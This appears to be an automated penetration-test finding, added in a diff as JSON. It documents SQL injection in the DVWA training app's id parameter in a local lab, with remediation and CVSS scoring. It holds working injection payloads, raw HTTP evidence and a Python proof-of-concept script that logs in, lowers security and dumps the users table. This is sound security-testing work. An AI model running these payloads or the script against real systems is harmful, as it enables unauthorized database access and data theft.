@@ -1,0 +1,43 @@
+[
+  {
+    "id": "vuln-0001",
+    "title": "SQL Injection in DVWA SQL Injection module (id parameter)",
+    "severity": "medium",
+    "timestamp": "2026-12-11 08:19:53 UTC",
+    "description": "The `id` GET parameter of the SQL Injection module at `/vulnerabilities/sqli/` is concatenated directly into a SQL query without sanitization, allowing an authenticated user to alter query logic and extract data from the `users` table. A tautology payload returns every row of the table, confirming unauthorized database read access.",
+    "impact": "An authenticated attacker can read arbitrary rows from the `users` table via boolean tautology, and the same injection point supports UNION-based extraction and error-based disclosure, extending to full database readability (all records returned: admin/admin, Gordon/Brown, Hack/Me, Pablo/Picasso, Bob/Smith). A raw SQL syntax error is also disclosed, revealing backend query structure.",
+    "target": "http://host.docker.internal:4280",
+    "technical_analysis": "The module handler (per the disclosed stack trace, `/vulnerabilities/sqli/source/low.php` line 11) builds its query by interpolating the raw `id` parameter into `SELECT first_name, last_name FROM users WHERE user_id = '$id'` and executes it via `mysqli_query` with no parameterization, escaping, or type validation. At DVWA security level Low, all input-sanitization controls are disabled, so the single-quote in the payload terminates the string literal and the appended `OR '1'='1` tautology makes the WHERE clause always true, returning every row of the `users` table. A lone quote (`id=1'`) additionally triggers an unhandled `mysqli_sql_exception` that discloses the SQL syntax error and source path, confirming the concatenation and enabling error-based enumeration.",
+    "poc_description": "1. Authenticate to DVWA at `/login.php` with the provided credentials and set security level to Low via `/security.php`.\n2. Submit the baseline request `GET /vulnerabilities/sqli/?id=1&Submit=Submit` and observe a single returned row (admin).\n3. Submit the payload `1' OR '1'='1` as the `id` parameter (URL-encoded: `1%27+OR+%271%27%3D%271`).\n4. Observe the response returns all five rows from the `users` table instead of one, confirming the injected tautology altered the query.",
+    "poc_script_code": "import requests\n\nbase = \"http://host.docker.internal:4280\"\ns = requests.Session()\n\n# Login (token scraped from login page)\npage = s.get(f\"{base}/login.php\").text\ntoken = page.split(\"user_token' value='\")[1].split(\"'\")[0]\ns.post(f\"{base}/login.php\", data={\"username\": \"admin\", \"password\": \"password\", \"Login\": \"Login\", \"user_token\": token})\n\n# Ensure security level is Low\npage = s.get(f\"{base}/security.php\").text\ntoken = page.split(\"user_token' value='\")[1].split(\"'\")[0]\ns.post(f\"{base}/security.php\", data={\"security\": \"low\", \"seclev_submit\": \"Submit\", \"user_token\": token})\n\n# Baseline: single row\nr = s.get(f\"{base}/vulnerabilities/sqli/\", params={\"id\": \"1\", \"Submit\": \"Submit\"})\nprint(\"baseline rows:\", r.text.count(\"First name:\"))\n\n# SQL injection payload: tautology returns all users\npayload = \"1' OR '1'='1\"\nr = s.get(f\"{base}/vulnerabilities/sqli/\", params={\"id\": payload, \"Submit\": \"Submit\"})\nprint(\"injected rows:\", r.text.count(\"First name:\"))\n# Extract the returned users-table data\nimport re\nrows = re.findall(r\"First name: (.*?)<br />Surname: (.*?)</pre>\", r.text)\nfor first, surname in rows:\n    print(first, surname)",
+    "remediation_steps": "Replace string concatenation with parameterized queries (prepared statements) so user input is never interpreted as SQL — e.g., bind the `id` value via `mysqli_prepare` with an integer-typed placeholder instead of interpolating it into the query text. Additionally, validate that `id` is numeric and reject non-conforming input, suppress raw database errors from responses by handling `mysqli_sql_exception` without echoing stack traces, and run DVWA at the Impossible security level, whose implementation demonstrates the correct parameterized pattern.",
+    "evidence": "Payload submitted to the vulnerable parameter (raw):\n\n```http\nGET /vulnerabilities/sqli/?id=1%27+OR+%271%27%3D%271&Submit=Submit HTTP/1.1\nHost: host.docker.internal:4280\nCookie: security=low; PHPSESSID=fa4aecffd1514dfe7dc9d93bfb527283\n```\n\nDecoded payload: `1' OR '1'='1`\n\nRaw HTTP response body (HTTP 200, excerpt from `<div class=\"vulnerable_code_area\">`) confirming data returned from the `users` table — all five rows:\n\n```html\n<pre>ID: 1' OR '1'='1<br />First name: admin<br />Surname: admin</pre>\n<pre>ID: 1' OR '1'='1<br />First name: Gordon<br />Surname: Brown</pre>\n<pre>ID: 1' OR '1'='1<br />First name: Hack<br />Surname: Me</pre>\n<pre>ID: 1' OR '1'='1<br />First name: Pablo<br />Surname: Picasso</pre>\n<pre>ID: 1' OR '1'='1<br />First name: Bob<br />Surname: Smith</pre>\n```\n\nBaseline control (`id=1`) returns only `ID: 1 / First name: admin / Surname: admin` — a single row — proving the payload caused the difference. Error-based confirmation (`id=1'`) returns an unhandled `mysqli_sql_exception: You have an error in your SQL syntax; ... near ''1''' at line 1 in /var/www/html/vulnerabilities/sqli/source/low.php:11`, disclosing the query structure and source path.",
+    "assumptions": "Assumes an authenticated DVWA session (credentials provided by the owner) with security level Low, both of which are the stated lab conditions; the injection point itself requires no privilege beyond an ordinary logged-in user.",
+    "counterevidence": "Actively sought mitigations: no input sanitization, escaping, WAF, or query parameterization is present at the Low security level; the error-based probe (`id=1'`) confirms raw concatenation by producing a database syntax error, and the tautology payload demonstrably changed the result set from one row to five rows versus the benign baseline. The only constraint found is that an authenticated session is required — which is a precondition of the module, not a control on the injection, and does not limit severity since any logged-in user can trigger it. The Impossible security level contains the correct parameterized fix, but it is not active in this configuration.",
+    "confidence": "high",
+    "severity_change_conditions": "Demonstrating UNION-based extraction of credentials (password hashes) from the `users` table or dumping other databases on the backend would raise confidentiality impact and severity; restricting the module to the Impossible security level would eliminate the finding.",
+    "fix_effort": "trivial",
+    "cvss": 6.5,
+    "cvss_breakdown": {
+      "attack_vector": "N",
+      "attack_complexity": "L",
+      "privileges_required": "L",
+      "user_interaction": "N",
+      "scope": "U",
+      "confidentiality": "H",
+      "integrity": "N",
+      "availability": "N"
+    },
+    "endpoint": "/vulnerabilities/sqli/",
+    "method": "GET",
+    "cwe": "CWE-89",
+    "http_exchange_ids": [
+      "15",
+      "16",
+      "17"
+    ],
+    "finding_class": "dynamic",
+    "agent_id": "56b17f36",
+    "agent_name": "Root Agent"
+  }
+]
